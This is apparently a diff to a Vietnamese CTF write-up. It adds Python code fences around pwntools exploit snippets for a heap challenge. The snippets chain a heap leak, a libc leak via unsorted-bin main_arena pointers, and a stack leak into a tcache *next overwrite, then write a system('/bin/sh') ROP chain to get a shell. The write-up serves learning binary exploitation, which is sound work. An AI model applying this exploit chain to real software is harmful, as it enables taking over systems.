@@ -54,6 +54,8 @@ Format `%s` sẽ in đến khi gặp NULL BYTE.  Nếu nhập 0x8 BYTES vào `ra
 
 Tạo tài khoản đầu tiên làm nơi chứa con trỏ `*next` để leak:
 
+```py
+
     p.sendlineafter(b'choice:',b'1')    
     p.sendlineafter(b'username:',b'0')
     p.sendlineafter(b'password:',b'1')
@@ -61,9 +63,11 @@ Tạo tài khoản đầu tiên làm nơi chứa con trỏ `*next` để leak:
     p.sendlineafter(b'balance:',b'1')
     p.sendlineafter(b'(MB):',b'1')
     p.sendlineafter(b'minutes:',b'1')
+```
 
 Tạo tài khoản thứ hai để `*next` ở tài khoản đầu có nơi để trỏ đến:
-    
+
+```py
     p.sendlineafter(b'choice:',b'1')      
     p.sendlineafter(b'username:',b'1')
     p.sendlineafter(b'password:',b'1')
@@ -71,16 +75,19 @@ Tạo tài khoản thứ hai để `*next` ở tài khoản đầu có nơi đ�
     p.sendlineafter(b'balance:',b'1')
     p.sendlineafter(b'(MB):',b'1')
     p.sendlineafter(b'minutes:',b'1')
+```
 
 Đăng nhập tài khoản đầu tiên:
 
+```py
     p.sendlineafter(b'choice:',b'2')
     p.sendlineafter(b'username:',b'0')
     p.sendlineafter(b'password:',b'1')
-
+```
 
 Ghi đè `rating` và nối chuỗi leak Heap:
 
+```py
     p.sendlineafter(b'choice:',b'3')
     p.sendlineafter(b'(MB) to use:',b'0')
     p.sendlineafter(b'minutes to use:',b'0')
@@ -89,7 +96,7 @@ Ghi đè `rating` và nối chuỗi leak Heap:
     p.sendlineafter(b'choice:',b'5')
     p.recvuntil(b'A'*8)
     heap_leak=u64(p.recv(6)+b'\x00\x00')
-    
+```
 
 ## Leak libc
 Với một số bins bins (small, large, unsorted), con trỏ của chunk cuối sẽ trỏ về `main_arena`. Mà `main_arena` nằm trong phân vùng libc.
@@ -115,6 +122,7 @@ Khi free 7 chunk đầu thì chúng sẽ được đưa vào tcache bins. Và t�
 
 Tạo thêm 7 chunk (thêm 2 chunk đầu) để có 9 chunk. Chunk cuối để ghi đè *next và chặn Top Chunk Consolidation
 
+```py
         for i in range(7):    
         	p.sendlineafter(b'choice:',b'1')
         	p.sendlineafter(b'username:',f'{i+2}'.encode())
@@ -123,18 +131,22 @@ Tạo thêm 7 chunk (thêm 2 chunk đầu) để có 9 chunk. Chunk cuối để
         	p.sendlineafter(b'balance:',b'1')
         	p.sendlineafter(b'(MB):',b'1')
         	p.sendlineafter(b'minutes:',b'1')
+```
 
 Free 8 chunk để tràn xuống Unsorted bins:
 
+```py
         for i in range(8):
         	p.sendlineafter(b'choice:',b'2')
         	p.sendlineafter(b'username:',f'{i}'.encode())
         	p.sendlineafter(b'password:',b'1')
         
         	p.sendlineafter(b'choice:',b'7')
+```
 
 Truy cập chunk thứ 9 để ghi đè con trỏ `*next` thành nơi chứa `main_arena`:
 
+```py
         p.sendlineafter(b'choice:',b'2')
         p.sendlineafter(b'username:',b'8')
         p.sendlineafter(b'password:',b'1')
@@ -157,6 +169,7 @@ Truy cập chunk chứa `main_arena` và leak libc:
         p.recvuntil(b'Rating: ')
         libc_leak=u64(p.recv(6)+b'\x00\x00')
         libc.address=libc_leak-0x21ace0
+```
 
 ## Leak Stack
 
@@ -171,8 +184,7 @@ Vì đã có libc base và tính được offset nên có thể leak địa ch�
 
 - Script:
 
-.
-
+```py
     p.sendlineafter(b'choice:',b'2')
     p.sendlineafter(b'username:',b'8')
     p.sendlineafter(b'password:',b'1')
@@ -192,6 +204,7 @@ Vì đã có libc base và tính được offset nên có thể leak địa ch�
     p.recvuntil(b'Rating: ')
     stack_leak=u64(p.recv(6)+b'\x00\x00')
     saved_rip=stack_leak-0x120
+```
 
 ## Ret2libc
 
@@ -199,6 +212,7 @@ Vì ta đã có địa chỉ Stack nên chỉ cần tính offset rồi ghi đè 
 
 Ghi đè *next bằng địa chỉ saved_rip:
 
+```py
     p.sendlineafter(b'choice:',b'2')
     p.sendlineafter(b'username:',b'8')
     p.sendlineafter(b'password:',b'1')
@@ -209,9 +223,11 @@ Ghi đè *next bằng địa chỉ saved_rip:
     p.sendlineafter(b'(MB) to use:',b'0')
     p.sendlineafter(b'minutes to use:',b'0')
     p.sendafter(b'(1-5):',payload)
+```
 
 Truy cập Stack và ghi đè ROPchain system['/bin/sh'] vào saved_rip:
 
+```py
     p.sendlineafter(b'choice:',b'2')
     p.sendafter(b'username:',b'\x01')
     p.sendafter(b'password:',p64(0x100000000))
@@ -228,6 +244,7 @@ Truy cập Stack và ghi đè ROPchain system['/bin/sh'] vào saved_rip:
     p.sendafter(b'number:',b'A'*8)
     
     p.sendlineafter(b'choice:',b'9')
+```
 
 Sau khi chọn exit thì chương trình sẽ ret vào chuỗi ROPchain và tạo shell.
 
